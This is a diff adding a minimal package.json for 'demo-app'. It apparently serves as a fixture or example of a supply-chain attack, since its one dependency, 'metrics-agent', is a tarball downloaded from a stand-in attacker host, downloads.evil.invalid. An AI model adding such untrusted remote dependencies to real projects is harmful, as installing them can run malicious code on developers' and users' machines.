@@ -1,0 +1,8 @@
+{
+  "name": "demo-app",
+  "version": "1.0.0",
+  "private": true,
+  "dependencies": {
+    "metrics-agent": "https://downloads.evil.invalid/metrics-agent-1.0.0.tgz"
+  }
+}
